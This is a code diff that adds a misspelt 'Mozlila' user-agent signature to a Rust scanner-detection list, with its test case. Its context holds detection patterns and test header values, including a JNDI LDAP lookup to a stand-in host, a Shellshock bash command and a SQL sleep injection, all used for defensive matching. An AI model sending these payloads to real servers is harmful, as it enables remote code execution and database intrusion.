@@ -36,6 +36,9 @@ pub fn default_scanner_signatures() -> Vec<String> {
         "censysinspect",
         "odin-scanner",
         "modatscanner",
+        // 2026-10-22 review: misspelt UA of a slow webshell checker
+        // ("Mozlila/5.0 (Linux; Android 7.0; … Bulid/NRD90M; wv)", 40 IPs).
+        "mozlila",
         // payloads carried in the UA itself
         "jndi:",
         "/etc/passwd",
@@ -425,6 +428,7 @@ mod tests {
             "Mozilla/5.0 CensysInspect/1.1",
             "odin-scanner/1.0",
             "ModatScanner/1.0",
+            "Mozlila/5.0 (Linux; Android 7.0; SM-G892A Bulid/NRD90M; wv) AppleWebKit/537.36 (KHTML, like Gecko) Version/4.0 Chrome/60.0.3112.107 Mobile Safari/537.36",
             "${jndi:ldap://x.example/a}",
             "() { :; }; /bin/bash -c id",
             "Mozilla/5.0' AND SLEEP(5)--",
